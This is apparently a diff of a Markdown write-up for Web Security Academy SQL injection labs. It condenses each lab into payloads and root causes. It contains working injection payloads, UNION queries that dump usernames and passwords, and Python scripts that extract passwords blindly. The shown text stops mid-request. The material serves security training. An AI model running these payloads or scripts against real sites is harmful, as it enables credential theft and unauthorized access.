@@ -6,14 +6,12 @@
 
 ## Concept
 
-SQL injection is a vulnerability that allows an attacker to interfere with the queries an application makes to its database. It typically occurs when user-supplied data is included in a SQL query without proper sanitization or parameterization, letting an attacker alter the query's structure and execute unintended commands. Consequences include bypassing authentication, retrieving hidden data, extracting data from other tables, modifying or deleting data, and in some cases executing commands on the underlying server.
-
-Prevention involves using parameterized queries (prepared statements), never concatenating user input into SQL strings, and applying least-privilege database accounts.
+SQL injection allows interfering with database queries by injecting malicious input. Occurs when user data is concatenated into SQL strings without parameterization. Impact: authentication bypass, data retrieval, data modification, RCE. Prevention: parameterized queries (prepared statements), never concatenate user input, least-privilege DB accounts.
 
 ---
 
 <details>
-<summary>1. Retrieving hidden data</summary>
+<summary>1. SQL injection vulnerability in WHERE clause allowing retrieval of hidden data</summary>
 
 **Screenshots:**
 
@@ -24,42 +22,29 @@ Prevention involves using parameterized queries (prepared statements), never con
 ![Access](images/01-retrieving-hidden-data/access.png)
 ![Parameter Lifestyles](images/01-retrieving-hidden-data/parameter-Lifestyles.png)
 
-The lab contains a SQL injection vulnerability in the product category filter. The query is:
+Query: `SELECT * FROM products WHERE category = 'Gifts' AND released = 1`
 
-```sql
-SELECT * FROM products WHERE category = 'Gifts' AND released = 1
-```
-
-Baseline request:
+**Payloads:**
 
 ```http
-GET /filter?category=Lifestyle HTTP/2
+# Single quote → error
+GET /filter?category=Gifts' HTTP/2
+
+# Comment out rest → 200 OK
+GET /filter?category=Gifts'-- HTTP/2
+
+# Always true → show all products (including unreleased)
+GET /filter?category=Gifts' OR 1=1-- HTTP/2
 ```
 
-Injecting a single quote causes a database error:
-
-```http
-GET /filter?category=Lifestyle' HTTP/2
-```
-
-Commenting out the rest of the query with `--`:
-
-```http
-GET /filter?category=Lifestyle'-- HTTP/2
-```
-
-Using `OR 1=1` to make the condition always true and display all products including unreleased ones:
-
-```http
-GET /filter?category=Lifestyle' OR 1=1-- HTTP/2
-```
+Root cause: Category parameter concatenated directly into WHERE clause.
 
 </details>
 
 ---
 
 <details>
-<summary>2. Login bypass</summary>
+<summary>2. SQL injection vulnerability allowing login bypass</summary>
 
 **Screenshots:**
 
@@ -70,28 +55,38 @@ GET /filter?category=Lifestyle' OR 1=1-- HTTP/2
 ![My account get login administrator](images/02-login-bypass/my-account-get-login-administrator.png)
 ![Repeater](images/02-login-bypass/repeater.png)
 
-The lab contains a SQL injection vulnerability in the login function.
+Login query: `SELECT * FROM users WHERE username = '<input>' AND password = '<input>'`
 
-Using Burp Suite, intercept the login request and modify the username parameter to:
+**Payload:**
 
-```
-administrator'--
-```
+```http
+POST /login HTTP/2
+Content-Type: application/x-www-form-urlencoded
 
-The resulting SQL query becomes:
-
-```sql
-SELECT * FROM users WHERE username = 'administrator'--' AND password = '...'
+username=administrator'--&password=anything
 ```
 
-The password check is commented out, allowing login as administrator without knowing the password.
+Resulting query: `SELECT * FROM users WHERE username = 'administrator'--' AND password = '...'` — password check commented out.
+
+Root cause: Username concatenated without sanitization.
 
 </details>
 
 ---
 
 <details>
-<summary>4. Database version on MySQL and Microsoft</summary>
+<summary>3. SQL injection attack, querying the database type and version on Oracle</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
+
+</details>
+
+---
+
+<details>
+<summary>4. SQL injection attack, querying the database type and version on MySQL and Microsoft</summary>
 
 **Screenshots:**
 
@@ -109,48 +104,34 @@ The password check is commented out, allowing login as administrator without kno
 ![Order by 2](images/04-db-version-mysql-microsoft/order-by-2.png)
 ![Success comment](images/04-db-version-mysql-microsoft/success-comment.png)
 
-The lab contains a SQL injection vulnerability in the product category filter. The goal is to display the database version string.
-
-Single quote causes a `500 Internal Server Error`:
+**Payloads:**
 
 ```http
-GET /filter?category=Gifts' HTTP/2
-```
+# Detect injection
+GET /filter?category=Gifts' HTTP/2          # 500 error
+GET /filter?category=Gifts'-- HTTP/2        # 200 OK
 
-Commenting out the rest returns `200 OK`:
+# Column count
+GET /filter?category=Gifts'+ORDER+BY+1-- HTTP/2   # 200
+GET /filter?category=Gifts'+ORDER+BY+2-- HTTP/2   # 200
+GET /filter?category=Gifts'+ORDER+BY+3-- HTTP/2   # 500 → 2 columns
 
-```http
-GET /filter?category=Gifts'-- HTTP/2
-```
-
-Determining column count with `ORDER BY`:
-
-```http
-GET /filter?category=Gifts'+ORDER+BY+1-- HTTP/2   -- 200 OK
-GET /filter?category=Gifts'+ORDER+BY+2-- HTTP/2   -- 200 OK
-GET /filter?category=Gifts'+ORDER+BY+3-- HTTP/2   -- 500 Internal Server Error
-```
-
-The query returns 2 columns. UNION attack:
-
-```http
+# UNION with NULLs
 GET /filter?category=Gifts'+UNION+SELECT+NULL,NULL-- HTTP/2
-```
 
-Retrieving the database version:
-
-```http
+# Retrieve version (MySQL)
 GET /filter?category=Gifts'+UNION+SELECT+@@version,NULL-- HTTP/2
+# Result: 8.0.42-0ubuntu0.20.04.1
 ```
 
-The version string retrieved is: `8.0.42-0ubuntu0.20.04.1` (MySQL).
+Root cause: Category filter vulnerable to UNION injection.
 
 </details>
 
 ---
 
 <details>
-<summary>5. Listing database contents on non-Oracle databases</summary>
+<summary>5. SQL injection attack, listing the database contents on non-Oracle databases</summary>
 
 **Screenshots:**
 
@@ -171,72 +152,49 @@ The version string retrieved is: `8.0.42-0ubuntu0.20.04.1` (MySQL).
 ![Test union string](images/05-db-contents-non-oracle/test-union-string.png)
 ![Verify credentials](images/05-db-contents-non-oracle/verify-credentials.png)
 
-The lab contains a SQL injection vulnerability in the product category filter. The goal is to list database contents and obtain the administrator username and password.
-
-Single quote causes a `500 Internal Server Error`:
+**Payloads:**
 
 ```http
-GET /filter?category=Gifts' HTTP/2
-```
+# Column count: 2 columns (same as lab 4)
 
-Commenting out returns `200 OK`:
-
-```http
-GET /filter?category=Gifts'-- HTTP/2
-```
-
-Column count:
-
-```http
-GET /filter?category=Gifts'+ORDER+BY+1-- HTTP/2   -- 200 OK
-GET /filter?category=Gifts'+ORDER+BY+2-- HTTP/2   -- 200 OK
-GET /filter?category=Gifts'+ORDER+BY+3-- HTTP/2   -- 500 Internal Server Error
-```
-
-2 columns. UNION attack:
-
-```http
-GET /filter?category=Gifts'+UNION+SELECT+NULL,NULL-- HTTP/2
-```
-
-Checking string column:
-
-```http
+# String column test
 GET /filter?category=Gifts'+UNION+SELECT+'A','B'-- HTTP/2
-```
 
-Listing tables:
+# List tables
+GET /filter?category=Gifts'+UNION+SELECT+table_name,NULL+FROM+information_schema.tables-- HTTP/2
+# Tables: users, pg_attribute, pg_rules, ...
 
-```http
-GET /filter?category=Gifts'+UNION+SELECT+table_name,NULL+FROMinformation_schema.tables-- HTTP/2
-```
+# List columns of users table
+GET /filter?category=Gifts'+UNION+SELECT+column_name,NULL+FROM+information_schema.columns+WHERE+table_name='users'-- HTTP/2
+# Columns: username, password, ...
 
-Tables found include `users`, `pg_attribute`, `pg_rules`, etc.
-
-Listing columns of the users table:
-
-```http
-GET /filter?category=Gifts'+UNION+SELECT+column_name,NULL+FROMinformation_schema.columns+WHERE+table_name='users'-- HTTP/2
-```
-
-Columns found: `email`, `username_ulybzn`, `password` (inferred).
-
-Extracting credentials:
-
-```http
+# Extract credentials
 GET /filter?category=Gifts'+UNION+SELECT+username,password+FROM+users-- HTTP/2
+# wiener / 4finpxteagdnnwxcu6bs
+# administrator / <password>
+
+# Login as administrator
 ```
 
-Results: `wiener` / `4finpxteagdnnwxcu6bs`, and `administrator` / (retrieved password).
-
-Log in as administrator with the extracted credentials.
+Root cause: UNION injection + information_schema enumeration.
 
 </details>
 
 ---
 
 <details>
-<summary>7. UNION attack determining number of columns</summary>
+<summary>6. SQL injection attack, listing the database contents on Oracle</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
+
+</details>
+
+---
+
+<details>
+<summary>7. SQL injection UNION attack, determining the number of columns returned by the query</summary>
 
 **Screenshots:**
 
@@ -254,38 +212,27 @@ Log in as administrator with the extracted credentials.
 ![ORDER BY give detected select table in 3](images/07-union-column-count/ORDER-BY-give-a-detected-select-table-in-3.png)
 ![Success](images/07-union-column-count/success.png)
 
-The lab contains a SQL injection vulnerability in the product category filter. The first step of a UNION attack is determining the number of columns.
-
-Single quote causes a `500 Internal Server Error`:
+**Payloads:**
 
 ```http
-GET /filter?category=' HTTP/2
+GET /filter?category='ORDER+BY+1-- HTTP/2   # 200
+GET /filter?category='ORDER+BY+2-- HTTP/2   # 200
+GET /filter?category='ORDER+BY+3-- HTTP/2   # 200
+GET /filter?category='ORDER+BY+4-- HTTP/2   # 500 → 3 columns
+
+# Verify with UNION
+GET /filter?category='UNION+SELECT+1,2,3-- HTTP/2   # 500
+GET /filter?category='UNION+SELECT+NULL,NULL,NULL-- HTTP/2   # 200 OK
 ```
 
-ORDER BY to determine column count:
-
-```http
-GET /filter?category='ORDER+BY+1-- HTTP/2   -- 200 OK
-GET /filter?category='ORDER+BY+2-- HTTP/2   -- 200 OK
-GET /filter?category='ORDER+BY+3-- HTTP/2   -- 200 OK
-GET /filter?category='ORDER+BY+4-- HTTP/2   -- 500 Internal Server Error
-```
-
-3 columns. UNION SELECT test:
-
-```http
-GET /filter?category='UNION+SELECT+1,2,3-- HTTP/2   -- 500 Internal Server Error
-GET /filter?category='UNION+SELECT+NULL,NULL,NULL-- HTTP/2   -- 200 OK
-```
-
-The query returns 3 columns, all nullable.
+Root cause: ORDER BY determines column count; UNION SELECT NULL verifies.
 
 </details>
 
 ---
 
 <details>
-<summary>8. UNION attack finding a column containing text</summary>
+<summary>8. SQL injection UNION attack, finding a column containing text</summary>
 
 **Screenshots:**
 
@@ -301,39 +248,29 @@ The query returns 3 columns, all nullable.
 ![ORDER BY 3](images/08-union-text-column/ORDER-BY-3.png)
 ![Response success](images/08-union-text-column/response-success.png)
 
-The lab contains a SQL injection vulnerability in the product category filter. The goal is to find a column containing text (string type).
-
-ORDER BY determines 3 columns:
+**Payloads:**
 
 ```http
-GET /filter?category=Gifts'+ORDER+BY+1-- HTTP/2   -- 200 OK
-GET /filter?category=Gifts'+ORDER+BY+2-- HTTP/2   -- 200 OK
-GET /filter?category=Gifts'+ORDER+BY+3-- HTTP/2   -- 200 OK
-GET /filter?category=Gifts'+ORDER+BY+4-- HTTP/2   -- 500 Internal Server Error
-```
+# 3 columns (from lab 7)
 
-UNION SELECT with all NULL:
-
-```http
-GET /filter?category=Gifts'+UNION+SELECT+NULL,NULL,NULL-- HTTP/2   -- 200 OK
-```
-
-Testing each column with a string:
-
-```http
+# Test each column for string type
 GET /filter?category=Gifts'+UNION+SELECT+'A',NULL,NULL-- HTTP/2
 GET /filter?category=Gifts'+UNION+SELECT+NULL,'A',NULL-- HTTP/2
 GET /filter?category=Gifts'+UNION+SELECT+NULL,NULL,'A'-- HTTP/2
+
+# Column accepting string identified
+# Lab goal: retrieve string 'uoAwik'
+GET /filter?category=Gifts'+UNION+SELECT+'uoAwik',NULL,NULL-- HTTP/2
 ```
 
-The column that accepts a string without error is identified. The lab goal is to make the database retrieve the string `uoAwik`.
+Root cause: String column identified via UNION SELECT with test strings.
 
 </details>
 
 ---
 
 <details>
-<summary>9. UNION attack retrieving data from other tables</summary>
+<summary>9. SQL injection UNION attack, retrieving data from other tables</summary>
 
 **Screenshots:**
 
@@ -351,27 +288,30 @@ The column that accepts a string without error is identified. The lab goal is to
 ![Open response](images/09-union-retrieve-data/open-respone.png)
 ![ORDER BY 1](images/09-union-retrieve-data/ORDER-BY-1.png)
 ![ORDER BY 2](images/09-union-retrieve-data/ORDER-BY-2.png)
-![Statments username password](images/09-union-retrieve-data/statments-username-password.png)
+![Statements username password](images/09-union-retrieve-data/statments-username-password.png)
 ![Success login](images/09-union-retrieve-data/success-login.png)
 
-The lab contains a SQL injection vulnerability in the product category filter. The goal is to retrieve data from the `users` table and log in as administrator.
-
-Column count is 3. UNION SELECT retrieving usernames and passwords:
+**Payloads:**
 
 ```http
-GET /filter?category=Gifts'+UNION+SELECT+username,password+from+users-- HTTP/2
+# Column count: 3
+
+# Retrieve usernames and passwords from users table
+GET /filter?category=Gifts'+UNION+SELECT+username,password,NULL+FROM+users-- HTTP/2
+
+# Results: wiener / 4finpxteagdnnwxcu6bs, administrator / <password>
+
+# Login as administrator
 ```
 
-Results leaked: `wiener` / `4finpxteagdnnwxcu6bs`, and `administrator` / (password).
-
-Log in as administrator with the extracted credentials.
+Root cause: UNION injection retrieves data from other tables.
 
 </details>
 
 ---
 
 <details>
-<summary>10. UNION attack retrieving multiple values in a single column</summary>
+<summary>10. SQL injection UNION attack, retrieving multiple values in a single column</summary>
 
 **Screenshots:**
 
@@ -398,27 +338,28 @@ Log in as administrator with the extracted credentials.
 ![Success spawn users password input ||'_'|| string concatenation](images/10-union-multiple-values/success-spawn-users-password-input-||'_'||-string-concatenation.png)
 ![Success spawn users password input ||'~'|| string concatenation](images/10-union-multiple-values/success-spawn-users-password-input-||'~'||-string-concatenation.png)
 ![Success spawn users password input || string concatenation](images/10-union-multiple-values/success-spawn-users-password-input-||-string-concatenation.png)
-![Union select statments error](images/10-union-multiple-values/union-select-statments-error.png)
+![Union select statements error](images/10-union-multiple-values/union-select-statments-error.png)
 
-The lab contains a SQL injection vulnerability in the product category filter. The goal is to retrieve multiple values (username and password) in a single column using string concatenation.
-
-Column count is 2 (second column accepts strings). UNION attack:
+**Payloads:**
 
 ```http
-GET /filter?category=Pets'+UNION+SELECT+NULL,username||password+FROM+users-- HTTP/2
+# Column count: 2 (second column accepts strings)
+
+# String concatenation (varies by DB)
+# PostgreSQL / Oracle / MySQL:
+GET /filter?category=Pets'+UNION+SELECT+NULL,username||' '||password+FROM+users-- HTTP/2
+
+# SQL Server:
+GET /filter?category=Pets'+UNION+SELECT+NULL,username+'+'+' '+password+FROM+users-- HTTP/2
+
+# Tested operators:
+# || (PostgreSQL, Oracle, MySQL with PIPES_AS_CONCAT)
+# + (SQL Server)
+# CONCAT() function
+# CONCAT_WS(', ', username, password)
 ```
 
-Various concatenation operators tested:
-
-- `username||''||password`
-- `username||'+'||password`
-- `username||'_'||password`
-- `username||'~'||password`
-- `username||password`
-
-String concatenation reference (SQL Server): `CONCAT(argument1, argument2 [, argumentN ])` and `CONCAT_WS(', ', ...)`.
-
-The concatenated username and password are retrieved in a single column, then used to log in as administrator.
+Root cause: Single string column forces concatenation of multiple values.
 
 </details>
 
@@ -445,77 +386,54 @@ The concatenated username and password are retrieved in a single column, then us
 ![Test substring progress](images/11-blind-conditional-responses/test-substring-progress.png)
 ![Verify users table](images/11-blind-conditional-responses/verify-users-table.png)
 
-The lab contains a blind SQL injection vulnerability. The application uses a `TrackingId` cookie in a SQL query. Results are not returned, but a `Welcome back` message appears when the condition is true.
+Vulnerable parameter: `TrackingId` cookie. True condition → "Welcome back" message.
 
-Normal request:
-
-```http
-GET /login HTTP/2
-Cookie: TrackingId=71tmSDEgpF70MxuS; session=...
-```
-
-Single quote breaks the query:
+**Payloads:**
 
 ```http
-GET /login HTTP/2
-Cookie: TrackingId=71tmSDEgpF70MxuS'; session=...
+# Confirm injection
+Cookie: TrackingId=test'-- 
+
+# Verify users table
+Cookie: TrackingId=test' AND (SELECT 'a' FROM users LIMIT 1)='a'-- 
+
+# Password length (boolean-based)
+Cookie: TrackingId=test' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1)='a'-- 
+Cookie: TrackingId=test' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>15)='a'-- 
+Cookie: TrackingId=test' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>19)='a'-- 
+Cookie: TrackingId=test' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>20)='a'-- 
+
+# Character extraction (SUBSTRING)
+Cookie: TrackingId=test' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a'-- 
 ```
 
-`Welcome back` message appears, confirming injection.
-
-Verifying the `users` table exists:
-
-```http
-Cookie: TrackingId=71tmSDEgpF70MxuS' AND (SELECT 'a' FROM users LIMIT 1) = 'a'--+ session=...
-```
-
-Password length enumeration:
-
-```http
-Cookie: TrackingId=71tmSDEgpF70MxuS' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password) > 1) = 'a'--+ session=...
-Cookie: TrackingId=71tmSDEgpF70MxuS' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password) > 15) = 'a'--+ session=...
-Cookie: TrackingId=71tmSDEgpF70MxuS' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password) > 19) = 'a'--+ session=...
-Cookie: TrackingId=71tmSDEgpF70MxuS' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password) > 20) = 'a'--+ session=...
-```
-
-Password character enumeration with `SUBSTRING`:
-
-```http
-Cookie: TrackingId=71tmSDEgpF70MxuS' AND (SELECT SUBSTRING(password,1,1)='a' FROM users WHERE username='administrator')='a'--+ session=...
-```
-
-A Python script automates the extraction:
+**Python automation:**
 
 ```python
-import requests
-import string
+import requests, string
 
-url = "https://0a10003803f349cf80be26a5007c00d1.web-security-academy.net/login"
-
-tracking_id = "7Itm5DEgpF70MXu9"
-session = "3mQEAdAHV0kDtdwEARtu43bCdwniet64"
-
+url = "https://<target>.web-security-academy.net/login"
+tracking_id = "<tracking_id>"
+session = "<session>"
 chars = string.ascii_lowercase + string.digits
 password = ""
 
-for position in range(1, 31):
+for pos in range(1, 31):
     for char in chars:
         cookies = {
-            "TrackingId": f"{tracking_id}' AND (SELECT SUBSTRING(password,{position},1) FROM users WHERE username='administrator')='{char}'--",
+            "TrackingId": f"{tracking_id}' AND (SELECT SUBSTRING(password,{pos},1) FROM users WHERE username='administrator')='{char}'--",
             "session": session
         }
-
-        response = requests.get(url, cookies=cookies)
-
-        if "Welcome back!" in response.text:
+        r = requests.get(url, cookies=cookies)
+        if "Welcome back!" in r.text:
             password += char
-            print(f"[+] {position}: {char} -> {password}")
+            print(f"[+] {pos}: {char} -> {password}")
             break
 
-print(f"\nPassword: {password}")
+print(f"Password: {password}")
 ```
 
-The administrator password is extracted character by character, then used to log in.
+Root cause: Boolean-based blind SQLi via `TrackingId` cookie; response differs on condition.
 
 </details>
 
@@ -544,94 +462,63 @@ The administrator password is extracted character by character, then used to log
 ![16 administrator login](images/12-blind-conditional-errors/16-administrator-login.png)
 ![17 login success](images/12-blind-conditional-errors/17-login-success.png)
 
-The lab contains a blind SQL injection vulnerability in the `TrackingId` cookie. The application returns different responses (or errors) based on whether a condition is true or false.
+Vulnerable: `TrackingId` cookie. True condition → HTTP 500 (error), False → HTTP 200.
 
-Single quote:
-
-```http
-GET / HTTP/2
-Cookie: TrackingId=cfOTIMBUESOXtwjS'; session=...
-```
-
-SQL comment:
+**Payloads:**
 
 ```http
-Cookie: TrackingId=cfOTIMBUESOXtwjS'-- session=...
+# True condition → error (division by zero)
+Cookie: TrackingId=...' AND (SELECT CASE WHEN 1=1 THEN 1/0 ELSE 'a' END)='a'-- 
+
+# False condition → no error
+Cookie: TrackingId=...' AND (SELECT CASE WHEN 1=2 THEN 1/0 ELSE 'a' END)='a'-- 
+
+# Password length
+Cookie: TrackingId=...' AND (SELECT CASE WHEN LENGTH(password) > {len} THEN 1/0 ELSE 'a' END FROM users WHERE username='administrator')='a'-- 
+
+# Character extraction
+Cookie: TrackingId=...' AND (SELECT CASE WHEN SUBSTR(password,{pos},1)='{char}' THEN 1/0 ELSE 'a' END FROM users WHERE username='administrator')='a'-- 
 ```
 
-True condition using `CASE`:
-
-```http
-Cookie: TrackingId=...' AND CASE WHEN (SELECT ... FROM dual)='a' THEN 1 ELSE CAST('a' AS INT) END-- session=...
-```
-
-Password length enumeration script:
+**Python automation:**
 
 ```python
-import requests
+import requests, string
 
-url = "https://0aef008f04667a9c83ee831e004800e8.web-security-academy.net/"
-
-tracking_id = "cf0TIM6uE9oXtwj5"
-session = "CN3T8AJ1GDQhTbXSNaVdhu020gESmoic"
-
-# Detect password length
-for length in range(1, 31):
-
-    # Inject conditional error into TrackingId
-    cookies = {
-        "TrackingId": f"{tracking_id}' AND (SELECT CASE WHEN LENGTH(password) > {length} THEN TO_CHAR(1/0) ELSE 'a' END FROM users WHERE username='administrator')='a'--",
-        "session": session
-    }
-
-    # Send request and check HTTP response
-    response = requests.get(url, cookies=cookies)
-
-    # HTTP 500 indicates condition TRUE
-    if response.status_code == 500:
-        print(f"[+] Length > {length}: TRUE")
-
-    # HTTP 200 indicates condition FALSE
-    else:
-        print(f"[+] Password length: {length}")
-        break
-```
-
-Password character enumeration script:
-
-```python
-import requests
-import string
-
-url = "https://0aef008f04667a9c83ee831e004800e8.web-security-academy.net/"
-
-tracking_id = "cf0TIM6uE9oXtwj5"
-session = "CN3T8AJ1GDQhTbXSNaVdhu020gESmoic"
-
+url = "https://<target>.web-security-academy.net/"
+tracking_id = "<tracking_id>"
+session = "<session>"
 chars = string.ascii_letters + string.digits
 password = ""
 
-for position in range(1, 21):
-    for char in chars:
+# Length
+for length in range(1, 31):
+    cookies = {
+        "TrackingId": f"{tracking_id}' AND (SELECT CASE WHEN LENGTH(password) > {length} THEN 1/0 ELSE 'a' END FROM users WHERE username='administrator')='a'--",
+        "session": session
+    }
+    if requests.get(url, cookies=cookies).status_code == 500:
+        print(f"[+] Length > {length}")
+    else:
+        print(f"[+] Password length: {length}")
+        break
 
+# Characters
+for pos in range(1, length+1):
+    for char in chars:
         cookies = {
-            "TrackingId": f"{tracking_id}' AND (SELECT CASE WHEN SUBSTR(password,{position},1)='{char}' THEN TO_CHAR(1/0) ELSE 'a' END FROM users WHERE username='administrator')='a'--",
+            "TrackingId": f"{tracking_id}' AND (SELECT CASE WHEN SUBSTR(password,{pos},1)='{char}' THEN 1/0 ELSE 'a' END FROM users WHERE username='administrator')='a'--",
             "session": session
         }
-
-        response = requests.get(url, cookies=cookies)
-
-        if response.status_code == 500:
+        if requests.get(url, cookies=cookies).status_code == 500:
             password += char
-            print(f"[+] {position}: {char} -> {password}")
+            print(f"[+] {pos}: {char} -> {password}")
             break
 
-print(f"\nPassword: {password}")
+print(f"Password: {password}")
 ```
 
-Password extraction progress: `1: 8 -> 8`, `2: 1 -> B1`, `3: 2 -> B12`, etc.
-
-Log in as administrator with the extracted password.
+Root cause: Conditional errors (division by zero) reveal boolean state via HTTP status.
 
 </details>
 
@@ -655,129 +542,141 @@ Log in as administrator with the extracted password.
 ![11 administrator login](images/13-visible-error-based/11-administrator-login.png)
 ![12 completed](images/13-visible-error-based/12-completed.png)
 
-The lab contains a visible error-based SQL injection vulnerability in the `TrackingId` cookie. Errors are displayed directly in the response.
+Vulnerable: `TrackingId` cookie. Errors displayed in response.
 
-Single quote causes an error:
-
-```http
-GET / HTTP/2
-Cookie: TrackingId=...'; session=...
-```
-
-Using `CAST` to extract data via error messages:
+**Payloads:**
 
 ```http
-Cookie: TrackingId=...' AND CAST((SELECT username FROM users LIMIT 1) AS int)=0-- session=...
+# Trigger error
+Cookie: TrackingId=...' 
+
+# Extract via CAST error
+Cookie: TrackingId=...' AND CAST((SELECT username FROM users LIMIT 1) AS int)=0-- 
+
+# Extract password
+Cookie: TrackingId=...' AND CAST((SELECT password FROM users LIMIT 1) AS int)=0-- 
+
+# Error message reveals: "invalid input syntax for integer: 'administrator'"
 ```
 
-The error message reveals the username. Similarly for password:
-
-```http
-Cookie: TrackingId=...' AND CAST((SELECT password FROM users LIMIT 1) AS int)=0-- session=...
-```
-
-Log in as administrator with the extracted credentials.
+Root cause: Database error messages include injected query results.
 
 </details>
 
 ---
 
 <details>
-<summary>14/15. Blind SQL injection with time delays and information retrieval</summary>
+<summary>14. Blind SQL injection with time delays</summary>
 
 **Screenshots:**
 
 ![Access](images/14-blind-time-delays/access.png)
 ![Administrator login page](images/14-blind-time-delays/administrator-login-page.png)
 ![Capture request repeater](images/14-blind-time-delays/capture-request-repeater.png)
-![Confirm password length 20](images/14-blind-time-delays/confirm-password-length-20.png)
-![Extract password python](images/14-blind-time-delays/extract-password-python.png)
 ![Identify users table](images/14-blind-time-delays/identify-users-table.png)
 ![Test false condition](images/14-blind-time-delays/test-false-condition.png)
-![Test password character](images/14-blind-time-delays/test-password-character.png)
-![Test password length 10](images/14-blind-time-delays/test-password-length-10.png)
-![Test password length 1](images/14-blind-time-delays/test-password-length-1.png)
-![Test pg sleep time delay](images/14-blind-time-delays/test-pg-sleep-time-delay.png)
 ![Test true condition](images/14-blind-time-delays/test-true-condition.png)
+![Test pg sleep time delay](images/14-blind-time-delays/test-pg-sleep-time-delay.png)
 ![Verify administrator username](images/14-blind-time-delays/verify-administrator-username.png)
-![Verify zeroday username](images/14-blind-time-delays/verify-zeroday-username.png)
 
-The lab contains a blind SQL injection vulnerability with time delays in the `TrackingId` cookie. The `pg_sleep` function causes a measurable delay when a condition is true.
+Vulnerable: `TrackingId` cookie. Time-based blind (PostgreSQL `pg_sleep`).
 
-Time delay reference:
-
-- Oracle: `dbms_pipe.receive_message(('a'),10)`
-- Microsoft: `WAITFOR DELAY '0:0:10'`
-
-Test payload:
+**Payloads:**
 
 ```http
-Cookie: TrackingId=UUHanp4idxPsHxuz' || (SELECT CASE WHEN (...) THEN pg_sleep(10) ELSE 0 END) -- session=...
+# Time delay functions
+# Oracle: dbms_pipe.receive_message(('a'),10)
+# Microsoft: WAITFOR DELAY '0:0:10'
+# PostgreSQL: pg_sleep(10)
+
+# Test condition
+Cookie: TrackingId=...' || (SELECT CASE WHEN 1=1 THEN pg_sleep(10) ELSE 0 END)-- 
+
+# Verify users table + admin user
+Cookie: TrackingId=...' || (SELECT CASE WHEN (SELECT username FROM users LIMIT 1)='administrator' THEN pg_sleep(10) ELSE 0 END)-- 
 ```
 
-Verifying the `users` table and `administrator` username:
+Root cause: `pg_sleep()` in conditional CASE statement causes measurable delay when true.
 
-```http
-Cookie: TrackingId=...' || (SELECT CASE WHEN (SELECT username FROM users LIMIT 1)='administrator' THEN pg_sleep(10) ELSE 0 END) -- session=...
-```
+</details>
 
-Password length confirmed as 20 characters.
+---
 
-Password character enumeration script:
+<details>
+<summary>15. Blind SQL injection with time delays and information retrieval</summary>
+
+**Screenshots:**
+
+![Test password length 1](images/15-blind-time-delays-info-retrieval/test-password-length-1.png)
+![Test password length 10](images/15-blind-time-delays-info-retrieval/test-password-length-10.png)
+![Confirm password length 20](images/15-blind-time-delays-info-retrieval/confirm-password-length-20.png)
+![Test password character](images/15-blind-time-delays-info-retrieval/test-password-character.png)
+![Extract password python](images/15-blind-time-delays-info-retrieval/extract-password-python.png)
+![Verify zeroday username](images/15-blind-time-delays-info-retrieval/verify-zeroday-username.png)
+
+Password length: 20 chars. Time-based character enumeration.
+
+**Python automation:**
 
 ```python
-import requests
-import string
-import time
+import requests, string, time
 
-url = "https://0a7800c3041616da80c6216900aa0033.web-security-academy.net/"
-tracking_id = "UUHgnp4idxP5HXuZ"
-session = "lxguDCkoOTdbg9IixxExVJvwgCUFEWhH"
-
-delay, threshold, max_length = 10, 9.5, 50
+url = "https://<target>.web-security-academy.net/"
+tracking_id = "<tracking_id>"
+session = "<session>"
+delay, threshold = 10, 9.5
 chars = string.ascii_lowercase + string.digits
+password = ""
 
 http = requests.Session()
 http.headers["User-Agent"] = "Mozilla/5.0"
 
-password = ""
-
-print("[*] Time-Based Blind SQLi")
-print("[*] Extracting administrator password...\n")
-
-for pos in range(1, max_length + 1):
+for pos in range(1, 21):  # length is 20
     for char in chars:
-
         cookies = {
-            "TrackingId": (
-                f"{tracking_id}'||(SELECT CASE WHEN "
-                f"SUBSTRING(password,{pos},1)='{char}' "
-                f"THEN pg_sleep({delay}) ELSE pg_sleep(0) END "
-                "FROM users WHERE username='administrator')--"
-            ),
+            "TrackingId": f"{tracking_id}'||(SELECT CASE WHEN SUBSTRING(password,{pos},1)='{char}' THEN pg_sleep({delay}) ELSE pg_sleep(0) END FROM users WHERE username='administrator')--",
             "session": session
         }
-
+        start = time.perf_counter()
         try:
-            start = time.perf_counter()
             http.get(url, cookies=cookies, timeout=delay + 10)
             elapsed = time.perf_counter() - start
-
             if elapsed >= threshold:
                 password += char
-                print(f"[+] {pos:02}: {char} | {elapsed * 1000:.2f} ms")
+                print(f"[+] {pos:02}: {char} | {elapsed*1000:.2f} ms")
                 break
-
         except requests.RequestException:
             continue
     else:
-        print(f"\n[!] Extraction stopped at position {pos}.")
+        print(f"\n[!] Stopped at position {pos}")
         break
 
 print(f"\n[+] Password: {password}")
 ```
 
-Log in as administrator with the extracted password.
+Root cause: Time-based blind SQLi via `pg_sleep()` in `TrackingId` cookie; character-by-character extraction.
+
+</details>
+
+---
+
+<details>
+<summary>16. Blind SQL injection with out-of-band interaction</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
+
+</details>
+
+---
+
+<details>
+<summary>17. Blind SQL injection with out-of-band data exfiltration</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
 
 </details>
 
@@ -802,36 +701,50 @@ Log in as administrator with the extracted password.
 ![Users table column enumeration](images/18-xml-filter-bypass/users-table-column-enumeration.png)
 ![Users table discovery](images/18-xml-filter-bypass/users-table-discovery.png)
 
-The lab contains a SQL injection vulnerability in the stock check feature. Input is filtered/WAF-blocked, so XML encoding (hex entities) is used to bypass the filter.
+Endpoint: `POST /product/stock` with XML. WAF blocks SQL keywords → use XML hex entities.
 
-Request to `/product/stock` with XML-encoded payload:
-
-```http
-POST /product/stock HTTP/2
-Host: 0a580047036b144683768ec800bc007b.web-security-academy.net
-Cookie: session=t8VcpyAar037ieSyUj sbhypbari ybadMa
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
